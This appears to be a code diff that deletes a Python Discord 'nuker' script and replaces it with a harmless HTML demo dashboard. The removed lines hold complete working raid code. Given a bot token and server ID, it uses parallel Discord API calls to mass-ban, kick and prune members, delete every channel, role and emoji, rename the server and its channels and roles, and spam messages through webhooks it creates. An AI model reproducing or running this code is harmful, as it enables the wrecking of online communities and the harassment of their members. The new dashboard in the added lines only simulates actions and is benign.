@@ -1,585 +1,150 @@
-import requests
-import time
-import random
-import os
-import concurrent.futures
-from concurrent.futures import ThreadPoolExecutor, as_completed
 
-class IttihadNukerUltra:
-    def __init__(self):
-        self.token = None
-        self.guild_id = None
-        self.session = requests.Session()
-        self.session.headers = {
-            'Authorization': '',
-            'Content-Type': 'application/json'
-        }
-        self.max_workers = 100
-    
-    def clear_screen(self):
-        os.system('cls' if os.name == 'nt' else 'clear')
-    
-    def print_banner(self):
-        banner = r"""                                               
- 
-                                                
- [1;31m                •••••••••                                                      ••••••••
-              •••       ••                                                   •••      •••
-             ••          ••                                                  •         ••
-            ••            •                                                 ••          ••
-           ••             •                                                 •           ••
-           ••            ••                  •••••••••••••                  •            ••••••••
-      ••••••             ••            •••••••••       •••••••••            •             ••    ••••
- ••••••• ••              ••        ••••••                    •••••••        •              •••     •••
-••                        ••     ••••                             •••••   •••                       •••
-•                          ••• •••                                    ••••••                          ••
-••                           •••                                       ••••                           ••
-••                          •••                                          •••                          ••
- •••                       ••                                             •••                        •••
-  ••••                    ••                                               •••       ••            ••••
-    •••••••••••••        •••                                                ••        •••••••••••••••
-                •••      ••                                                  ••    ••••
-                  ••••   •                                                   •• ••••
-                    ••••••                                                   •••••
-                       •••                                                   •••
-                        ••  •       •••••••                  •••••••      •• ••
-                         •• •    •••••••••••••             ••••••••••••   •• ••
-                         •• •   •••         •••          •••         •••  •• ••
-                          •••   ••           •••         ••            •• •••••
-                          •••  ••             ••         ••            •• ••••
-                         •••    ••           •••  ••••   •••          •••  •••
-                       •••       ••••     ••••  ••••••••  ••••     •••••    •••
-                       ••         ••••••••••   •• ••• •••   •••••••••        ••
-                        ••                     •• •••  ••                    ••
-                         •••                   •  ••••  •                    ••
-                          ••••                ••  ••••  ••               •••••
-                            •••••••••          • ••  •••••          ••••••••
-                             ••••••••••        ••••    ••         •••  ••••
-                            •••••    •••        ••••••••         ••   ••••••
-                          •••  •••    ••                         ••   ••   •••
-                       ••••     ••    ••                        ••    ••    ••••
-                     ••••       ••     •••••••• ••• ••• ••••••••••    ••      ••••
-                  ••••          •• •   ••• • • •• ••• •• •• •• ••     ••         •••••
-             ••••••             •• •   ••••••• •   ••  •  •  ••••  •• ••           ••••••
-   ••••••••••••                 •••••   •••••••••••••••••••••••••  ••••                •••••••••••••••
- •••                             ••••     ••••• • •••••• •••••••   ••••                             ••••
- ••                            ••••••         ••••••••••••••       •••••                              •••
- •                           •••    •                             ••  ••••                             ••
- •                         •••      ••                           ••     ••••                            •
- ••                       •••        •••                        •••       •••                          ••
-  ••      •              ••            ••                      ••           ••                       •••
-   •••    •••            ••             •••                  •••             •              ••    ••••
-    •••••••••            ••              ••••••••••••••••••••••              •             ••••••••
-            ••            ••                                                 ••           ••••
-            ••            ••                                                 ••           ••
-             ••           ••                                                 •••         ••
-              ••••      ••••                                                  •••      •••
-                ••••••••••                                                     •••••••••
-[0m        
-       Dev by Talal brooo hhhhhhhh
-    https://guns.lol/marwanxp
-     »»---------------►                                                              
-                                                                                                                                                                                            
-"""
-        print("\033[96m" + banner + "\033[0m")
-    
-    def print_menu(self):
-        menu = """
-╔══════════════════════════════════════════════════════════════════════════════╗
-║                              CONTROL PANEL                                   ║
-╠══════════════════════════════════════════════════════════════════════════════╣
-║ | \033[94m(1) Ban Members\033[0m      | \033[94m(2) Delete Channels\033[0m    | \033[94m(3) Kick Members\033[0m      |    ║
-║ | \033[94m(4) Prune Members\033[0m    | \033[94m(5) Create Channels\033[0m    | \033[94m(6) Spam Channels\033[0m     |    ║
-║ | \033[94m(7) Create Roles\033[0m     | \033[94m(8) Delete Roles\033[0m       | \033[94m(9) Delete Emojis\033[0m     |    ║
-║ | \033[94m(10) Rename Server\033[0m   | \033[94m(11) Rename Channels\033[0m   | \033[94m(12) Rename Roles\033[0m     |    ║
-║ | \033[94m(13) Webhook Spammer\033[0m | \033[94m(14) Credits\033[0m           | \033[94m(15) Exit\033[0m             |    ║
-╚══════════════════════════════════════════════════════════════════════════════╝
-"""
-        print(menu)
-    
-    def get_input(self, prompt):
-        return input(f"\033[95m╰─➤ {prompt}: \033[0m").strip()
-    
-    def setup(self):
-        self.clear_screen()
-        self.print_banner()
-        
-        print("\033[93mNuker Setup\033[0m")
-        print("\033[90m" + "=" * 50 + "\033[0m")
-        
-        self.token = self.get_input("Enter Bot Token")
-        if not self.token.startswith('Bot '):
-            self.token = f'Bot {self.token}'
-        
-        self.guild_id = self.get_input("Enter Server ID")
-        
-        self.session.headers['Authorization'] = self.token
-        
-        if not self.check_bot():
-            return False
-        
-        return True
-    
-    def check_bot(self):
-        try:
-            r = self.session.get('https://discord.com/api/v9/users/@me')
-            if r.status_code == 200:
-                bot_data = r.json()
-                print(f"\033[92mBot: {bot_data['username']}#{bot_data.get('discriminator', '0000')}\033[0m")
-                
-                r2 = self.session.get(f'https://discord.com/api/v9/guilds/{self.guild_id}')
-                if r2.status_code == 200:
-                    server_data = r2.json()
-                    print(f"\033[92mServer: {server_data['name']}\033[0m")
-                    return True
-                else:
-                    print(f"\033[91mCannot access server: {r2.status_code}\033[0m")
-                    return False
-            else:
-                print(f"\033[91mInvalid token: {r.status_code}\033[0m")
-                return False
-        except Exception as e:
-            print(f"\033[91mError: {e}\033[0m")
-            return False
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>ABO 7RB | CONTROL</title>
+<style>
+*{box-sizing:border-box}
+body{
+ margin:0;background:#050505;color:#eee;
+ font-family:Arial,sans-serif;padding:20px
+}
+.container{max-width:850px;margin:auto}
+header{
+ border:1px solid #a71919;padding:22px;
+ border-radius:14px;background:#100707;
+ text-align:center;margin-bottom:18px
+}
+h1{color:#ff3030;letter-spacing:3px}
+.panel{
+ background:#100c0c;border:1px solid #501515;
+ border-radius:12px;padding:18px;margin:14px 0
+}
+h2{color:#ff4545;font-size:18px}
+input{
+ width:100%;padding:13px;margin:8px 0;
+ background:#080808;border:1px solid #752020;
+ border-radius:8px;color:white
+}
+button{
+ padding:12px;background:#a71919;color:white;
+ border:0;border-radius:8px;cursor:pointer;
+ margin:5px;font-weight:bold
+}
+button:hover{background:#e32636}
+.status{color:#40db83}
+.log{
+ background:#080808;border:1px solid #292020;
+ padding:12px;border-radius:8px;
+ margin:7px 0;font-size:13px
+}
+.grid{display:grid;grid-template-columns:1fr 1fr;gap:10px}
+@media(max-width:500px){.grid{grid-template-columns:1fr}}
+small{color:#999}
+</style>
+</head>
+<body>
+<div class="container">
 
-    def delete_roles(self):
-        print("\033[96m DELETING ALL ROLES - ULTRA FAST\033[0m")
-        try:
-            
-            roles = self.session.get(f'https://discord.com/api/v9/guilds/{self.guild_id}/roles').json()
-            
-            
-            roles_to_delete = [role for role in roles if role['name'] != '@everyone' and not role.get('managed', False)]
-            
-            if not roles_to_delete:
-                print("\033[91mNo roles found to delete!\033[0m")
-                return
-            
-            print(f"\033[93mFound {len(roles_to_delete)} roles to delete\033[0m")
-            
-            def delete_role(role):
-                try:
-                    
-                    r = self.session.delete(f'https://discord.com/api/v9/guilds/{self.guild_id}/roles/{role["id"]}')
-                    return role, r.status_code == 204, r.status_code
-                except Exception as e:
-                    return role, False, str(e)
-            
-            
-            deleted_count = 0
-            failed_count = 0
-            
-            with ThreadPoolExecutor(max_workers=min(len(roles_to_delete), 100)) as executor:
-                
-                future_to_role = {executor.submit(delete_role, role): role for role in roles_to_delete}
-                
-                for future in as_completed(future_to_role):
-                    role, success, status = future.result()
-                    if success:
-                        deleted_count += 1
-                        print(f"\033[92m Deleted role: {role['name']}\033[0m")
-                    else:
-                        failed_count += 1
-                        print(f"\033[91m Failed to delete: {role['name']} (Status: {status})\033[0m")
-            
-            print(f"\033[92m DELETE COMPLETE: {deleted_count}/{len(roles_to_delete)} roles deleted\033[0m")
-            if failed_count > 0:
-                print(f"\033[91mFailed to delete {failed_count} roles\033[0m")
-                
-            
-            remaining_roles = self.session.get(f'https://discord.com/api/v9/guilds/{self.guild_id}/roles').json()
-            remaining_count = len([r for r in remaining_roles if r['name'] != '@everyone' and not r.get('managed', False)])
-            print(f"\033[93mRemaining roles: {remaining_count}\033[0m")
-            
-        except Exception as e:
-            print(f"\033[91mError: {e}\033[0m")
+<header>
+<h1>ABO 7RB</h1>
+<p>DISCORD SERVER CONTROL</p>
+<small>VERSION 1.0.0 | SYSTEM ONLINE</small>
+</header>
 
-    def create_channels(self):
-        print("\033[96m CREATING CHANNELS\033[0m")
-        try:
-            channel_name = self.get_input("Enter channel name")
-            num_channels = int(self.get_input("How many channels to create"))
-            
-            print(f"\033[93mCreating {num_channels} channels\033[0m")
-            
-            def create_channel(i):
-                try:
-                    session = requests.Session()
-                    session.headers.update({'Authorization': self.token, 'Content-Type': 'application/json'})
-                    data = {'name': f'{channel_name}', 'type': 0}
-                    r = session.post(f'https://discord.com/api/v9/guilds/{self.guild_id}/channels', json=data)
-                    return i, r.status_code in [200, 201]
-                except:
-                    return i, False
-            
-            with ThreadPoolExecutor(max_workers=min(num_channels, 50)) as executor:
-                futures = [executor.submit(create_channel, i) for i in range(num_channels)]
-                
-                created_count = 0
-                for future in as_completed(futures):
-                    i, success = future.result()
-                    if success:
-                        created_count += 1
-                        print(f"\033[92m Created channel: {channel_name}\033[0m")
-            
-            print(f"\033[92m CREATE COMPLETE: {created_count}/{num_channels} channels\033[0m")
-            
-        except Exception as e:
-            print(f"\033[91mError: {e}\033[0m")
+<div class="panel">
+<h2>01 / SYSTEM STATUS</h2>
+<p class="status">● SYSTEM ONLINE</p>
+<p>Dashboard: Active</p>
+<p>Security: Enabled</p>
+<p>Bot Connection: Demo Mode</p>
+</div>
 
-    def create_roles(self):
-        print("\033[96m CREATING ROLES\033[0m")
-        try:
-            role_name = self.get_input("Enter role name")
-            num_roles = int(self.get_input("How many roles to create"))
-            
-            print(f"\033[93mCreating {num_roles} roles\033[0m")
-            
-            def create_role(i):
-                try:
-                    session = requests.Session()
-                    session.headers.update({'Authorization': self.token, 'Content-Type': 'application/json'})
-                    data = {
-                        'name': f'{role_name}',
-                        'color': random.randint(0, 0xFFFFFF)
-                    }
-                    r = session.post(f'https://discord.com/api/v9/guilds/{self.guild_id}/roles', json=data)
-                    return i, r.status_code in [200, 201]
-                except:
-                    return i, False
-            
-            with ThreadPoolExecutor(max_workers=min(num_roles, 50)) as executor:
-                futures = [executor.submit(create_role, i) for i in range(num_roles)]
-                
-                created_count = 0
-                for future in as_completed(futures):
-                    i, success = future.result()
-                    if success:
-                        created_count += 1
-                        print(f"\033[92m Created role: {role_name}\033[0m")
-            
-            print(f"\033[92m CREATE COMPLETE: {created_count}/{num_roles} roles\033[0m")
-            
-        except Exception as e:
-            print(f"\033[91mError: {e}\033[0m")
+<div class="panel">
+<h2>02 / BOT CONFIGURATION</h2>
+<input id="botName" placeholder="Bot Name">
+<input id="serverId" placeholder="Discord Server ID">
+<button onclick="connect()">CONNECT DEMO</button>
+<p id="connection">Disconnected</p>
+<small>لا تدخل توكن البوت هنا. هذه واجهة تجريبية.</small>
+</div>
 
-    def delete_channels(self):
-        print("\033[96m ELETING ALL CHANNELS\033[0m")
-        try:
-            channels = self.session.get(f'https://discord.com/api/v9/guilds/{self.guild_id}/channels').json()
-            
-            if not channels:
-                print("\033[91mNo channels found!\033[0m")
-                return
-            
-            print(f"\033[93mFound {len(channels)} channels to delete\033[0m")
-            
-            def delete_channel(channel):
-                try:
-                    session = requests.Session()
-                    session.headers.update({'Authorization': self.token, 'Content-Type': 'application/json'})
-                    r = session.delete(f'https://discord.com/api/v9/channels/{channel["id"]}')
-                    return channel, r.status_code == 200
-                except:
-                    return channel, False
-            
-            with ThreadPoolExecutor(max_workers=min(len(channels), 50)) as executor:
-                futures = [executor.submit(delete_channel, channel) for channel in channels]
-                
-                deleted_count = 0
-                for future in as_completed(futures):
-                    channel, success = future.result()
-                    if success:
-                        deleted_count += 1
-                        print(f"\033[92m Deleted: {channel.get('name', 'Unknown')}\033[0m")
-            
-            print(f"\033[92m DELETE COMPLETE: {deleted_count}/{len(channels)} channels\033[0m")
-            
-        except Exception as e:
-            print(f"\033[91mError: {e}\033[0m")
+<div class="panel">
+<h2>03 / SECURITY CENTER</h2>
+<div class="grid">
+<button onclick="scan()">SCAN SERVER</button>
+<button onclick="protect()">ENABLE PROTECTION</button>
+<button onclick="check()">CHECK PERMISSIONS</button>
+<button onclick="clearLogs()">CLEAR LOGS</button>
+</div>
+<p id="security">Security: Waiting...</p>
+</div>
 
-    def ban_members(self):
-        print("\033[96m BANNING MEMBERS\033[0m")
-        try:
-            members = self.session.get(f'https://discord.com/api/v9/guilds/{self.guild_id}/members?limit=1000').json()
-            
-            if not members:
-                print("\033[91mNo members found!\033[0m")
-                return
-            
-            print(f"\033[93mBanning {len(members)} members\033[0m")
-            
-            def ban_member(member):
-                if 'user' in member:
-                    try:
-                        session = requests.Session()
-                        session.headers.update({'Authorization': self.token, 'Content-Type': 'application/json'})
-                        user_id = member['user']['id']
-                        r = session.put(f'https://discord.com/api/v9/guilds/{self.guild_id}/bans/{user_id}')
-                        return member, r.status_code == 200
-                    except:
-                        return member, False
-                return member, False
-            
-            with ThreadPoolExecutor(max_workers=min(len(members), 50)) as executor:
-                futures = [executor.submit(ban_member, member) for member in members]
-                
-                banned_count = 0
-                for future in as_completed(futures):
-                    member, success = future.result()
-                    if success:
-                        banned_count += 1
-                        print(f"\033[92m Banned: {member['user']['username']}\033[0m")
-            
-            print(f"\033[92m BAN COMPLETE: {banned_count}/{len(members)} members\033[0m")
-            
-        except Exception as e:
-            print(f"\033[91mError: {e}\033[0m")
+<div class="panel">
+<h2>04 / ACTIVITY LOGS</h2>
+<div id="logs">
+<div class="log">[SYSTEM] Dashboard initialized.</div>
+</div>
+</div>
 
-    def kick_members(self):
-        print("\033[96m KICKING MEMBERS\033[0m")
-        try:
-            members = self.session.get(f'https://discord.com/api/v9/guilds/{self.guild_id}/members?limit=1000').json()
-            
-            if not members:
-                print("\033[91mNo members found!\033[0m")
-                return
-            
-            print(f"\033[93mKicking {len(members)} members\033[0m")
-            
-            def kick_member(member):
-                if 'user' in member:
-                    try:
-                        session = requests.Session()
-                        session.headers.update({'Authorization': self.token, 'Content-Type': 'application/json'})
-                        user_id = member['user']['id']
-                        r = session.delete(f'https://discord.com/api/v9/guilds/{self.guild_id}/members/{user_id}')
-                        return member, r.status_code == 204
-                    except:
-                        return member, False
-                return member, False
-            
-            with ThreadPoolExecutor(max_workers=min(len(members), 50)) as executor:
-                futures = [executor.submit(kick_member, member) for member in members]
-                
-                kicked_count = 0
-                for future in as_completed(futures):
-                    member, success = future.result()
-                    if success:
-                        kicked_count += 1
-                        print(f"\033[92mKicked: {member['user']['username']}\033[0m")
-            
-            print(f"\033[92m KICK COMPLETE: {kicked_count}/{len(members)} members\033[0m")
-            
-        except Exception as e:
-            print(f"\033[91mError: {e}\033[0m")
+<div class="panel">
+<h2>05 / ABOUT</h2>
+<p>Developer: ABO 7RB</p>
+<p>Project: Discord Control</p>
+<p>Interface: HTML / CSS / JavaScript</p>
+</div>
 
-    def delete_emojis(self):
-        print("\033[96m🔥 DELETING EMOJIS\033[0m")
-        try:
-            emojis = self.session.get(f'https://discord.com/api/v9/guilds/{self.guild_id}/emojis').json()
-            
-            if not emojis:
-                print("\033[91mNo emojis found!\033[0m")
-                return
-            
-            print(f"\033[93mDeleting {len(emojis)} emojis\033[0m")
-            
-            def delete_emoji(emoji):
-                try:
-                    session = requests.Session()
-                    session.headers.update({'Authorization': self.token, 'Content-Type': 'application/json'})
-                    r = session.delete(f'https://discord.com/api/v9/guilds/{self.guild_id}/emojis/{emoji["id"]}')
-                    return emoji, r.status_code == 204
-                except:
-                    return emoji, False
-            
-            with ThreadPoolExecutor(max_workers=min(len(emojis), 50)) as executor:
-                futures = [executor.submit(delete_emoji, emoji) for emoji in emojis]
-                
-                deleted_count = 0
-                for future in as_completed(futures):
-                    emoji, success = future.result()
-                    if success:
-                        deleted_count += 1
-                        print(f"\033[92m Deleted emoji: {emoji['name']}\033[0m")
-            
-            print(f"\033[92m🔥 DELETE COMPLETE: {deleted_count}/{len(emojis)} emojis\033[0m")
-            
-        except Exception as e:
-            print(f"\033[91mError: {e}\033[0m")
+</div>
 
-    def rename_channels(self):
-        print("\033[96m RENAMING CHANNELS\033[0m")
-        try:
-            new_name = self.get_input("Enter new channel name")
-            channels = self.session.get(f'https://discord.com/api/v9/guilds/{self.guild_id}/channels').json()
-            
-            if not channels:
-                print("\033[91mNo channels found!\033[0m")
-                return
-            
-            print(f"\033[93mRenaming {len(channels)} channels\033[0m")
-            
-            def rename_channel(channel):
-                try:
-                    session = requests.Session()
-                    session.headers.update({'Authorization': self.token, 'Content-Type': 'application/json'})
-                    data = {'name': f'{new_name}'}
-                    r = session.patch(f'https://discord.com/api/v9/channels/{channel["id"]}', json=data)
-                    return channel, r.status_code == 200
-                except:
-                    return channel, False
-            
-            with ThreadPoolExecutor(max_workers=min(len(channels), 50)) as executor:
-                futures = [executor.submit(rename_channel, channel) for channel in channels]
-                
-                renamed_count = 0
-                for future in as_completed(futures):
-                    channel, success = future.result()
-                    if success:
-                        renamed_count += 1
-                        print(f"\033[92mRenamed channel\033[0m")
-            
-            print(f"\033[92m🔥 RENAME COMPLETE: {renamed_count}/{len(channels)} channels\033[0m")
-            
-        except Exception as e:
-            print(f"\033[91mError: {e}\033[0m")
+<script>
+const logs=document.getElementById("logs");
 
-    def rename_roles(self):
-        print("\033[96m RENAMING ROLES\033[0m")
-        try:
-            new_name = self.get_input("Enter new role name")
-            roles = self.session.get(f'https://discord.com/api/v9/guilds/{self.guild_id}/roles').json()
-            
-            roles_to_rename = [role for role in roles if role['name'] != '@everyone']
-            
-            if not roles_to_rename:
-                print("\033[91mNo roles found!\033[0m")
-                return
-            
-            print(f"\033[93mRenaming {len(roles_to_rename)} roles\033[0m")
-            
-            def rename_role(role):
-                try:
-                    session = requests.Session()
-                    session.headers.update({'Authorization': self.token, 'Content-Type': 'application/json'})
-                    data = {'name': f'{new_name}'}
-                    r = session.patch(f'https://discord.com/api/v9/guilds/{self.guild_id}/roles/{role["id"]}', json=data)
-                    return role, r.status_code == 200
-                except:
-                    return role, False
-            
-            with ThreadPoolExecutor(max_workers=min(len(roles_to_rename), 50)) as executor:
-                futures = [executor.submit(rename_role, role) for role in roles_to_rename]
-                
-                renamed_count = 0
-                for future in as_completed(futures):
-                    role, success = future.result()
-                    if success:
-                        renamed_count += 1
-                        print(f"\033[92m Renamed role\033[0m")
-            
-            print(f"\033[92m RENAME COMPLETE: {renamed_count}/{len(roles_to_rename)} roles\033[0m")
-            
-        except Exception as e:
-            print(f"\033[91mError: {e}\033[0m")
+function addLog(message){
+ const item=document.createElement("div");
+ item.className="log";
+ item.textContent="[SYSTEM] "+message;
+ logs.prepend(item);
+}
 
-    def webhook_spammer(self):
-        print("\033[96mWEBHOOK SPAMMER\033[0m")
-        try:
-            channels = self.session.get(f'https://discord.com/api/v9/guilds/{self.guild_id}/channels').json()
-            text_channels = [ch for ch in channels if ch['type'] == 0]
-            
-            if not text_channels:
-                print("\033[91mNo text channels found!\033[0m")
-                return
-            
-            message = self.get_input("Enter message to spam")
-            spam_count = int(self.get_input("How many times to spam each webhook"))
-            
-            webhooks = []
-            
-            print(f"\033[93mCreating webhooks in {len(text_channels)} channels\033[0m")
-            for channel in text_channels:
-                try:
-                    webhook_data = {'name': 'Vapo-Spam'}
-                    response = self.session.post(f'https://discord.com/api/v9/channels/{channel["id"]}/webhooks', json=webhook_data)
-                    if response.status_code == 200:
-                        webhook = response.json()
-                        webhooks.append(webhook['url'])
-                        print(f"\033[92m Created webhook in: {channel['name']}\033[0m")
-                except:
-                    continue
-            
-            print(f"\033[93mCreated {len(webhooks)} webhooks\033[0m")
-            
-            print(f"\033[93mSpamming {spam_count} messages through {len(webhooks)} webhooks\033[0m")
-            
-            def spam_message(webhook_url, i):
-                try:
-                    data = {'content': f"{message}"}
-                    response = requests.post(webhook_url, json=data, timeout=2)
-                    return response.status_code == 200
-                except:
-                    return False
-            
-            total_messages = len(webhooks) * spam_count
-            sent_count = 0
-            
-            for i in range(spam_count):
-                with ThreadPoolExecutor(max_workers=50) as executor:
-                    futures = [executor.submit(spam_message, webhook_url, i) for webhook_url in webhooks]
-                    
-                    for future in as_completed(futures):
-                        if future.result():
-                            sent_count += 1
-                
-                print(f"\033[92mSent batch {i+1}/{spam_count}\033[0m")
-            
-            print(f"\033[92m SPAM COMPLETE: {sent_count}/{total_messages} messages sent\033[0m")
-            
-        except Exception as e:
-            print(f"\033[91mError: {e}\033[0m")
+function connect(){
+ const name=document.getElementById("botName").value.trim();
+ const id=document.getElementById("serverId").value.trim();
 
-    def prune_members(self):
-        print("\033[96mPRUNING MEMBERS\033[0m")
-        try:
-            data = {'days': 7}
-            r = self.session.post(f'https://discord.com/api/v9/guilds/{self.guild_id}/prune', json=data)
-            if r.status_code == 200:
-                result = r.json()
-                print(f"\033[92mPruned {result.get('pruned', 0)} members\033[0m")
-            else:
-                print(f"\033[91mPrune failed: {r.status_code}\033[0m")
-        except Exception as e:
-            print(f"\033[91mError: {e}\033[0m")
+ if(!name||!id){
+  alert("Enter bot name and server ID");
+  return;
+ }
 
-    def rename_server(self):
-        print("\033[96mRENAMING SERVER\033[0m")
-        try:
-            new_name = self.get_input("Enter new server name")
-            data = {'name': new_name}
-            r = self.session.patch(f'https://discord.com/api/v9/guilds/{self.guild_id}', json=data)
-            if r.status_code == 200:
-                print(f"\033[92mServer renamed to: {new_name}\033[0m")
-            else:
-                print(f"\033[91mRename failed: {r.status_code}\033[0m")
-        except Exception as e:
-            print(f"\033[91mError: {e}\033[0m")
+ document.getElementById("connection").textContent=
+ "Demo connection initialized.";
 
-    def credits(self):
-        print("\033[96mCREDITS\033[0m")
-        print("\033[90m" + "=" * 50 + "\033[0m")
-        print("\033[94mVapo Nuker 1.0v\033[0m")
-        print("\033[93mDeveloped by: Marwan_exe\033[0m")
-        print("\033[95mContact: discord.gg/vapo\033[0m")
-        print("\033[91mUse responsibly!\033[0m")
+ addLog("Demo configuration loaded.");
+}
 
-    def run(self):
-        if not self.setup():
-            input("\nPress Enter to exit...")
-            return
-        
-        while True:
-            self.clear_screen()
+function scan(){
+ document.getElementById("security").textContent=
+ "Demo scan completed. No live server was accessed.";
+ addLog("Demo security scan completed.");
+}
+
+function protect(){
+ document.getElementById("security").textContent=
+ "Protection enabled in demo mode.";
+ addLog("Protection simulation enabled.");
+}
+
+function check(){
+ document.getElementById("security").textContent=
+ "Permission review: Demo only.";
+ addLog("Permission review completed.");
+}
+
+function clearLogs(){
+ logs.innerHTML="";
+ addLog("Logs cleared.");
+}
+</script>
+</body>
+</html>
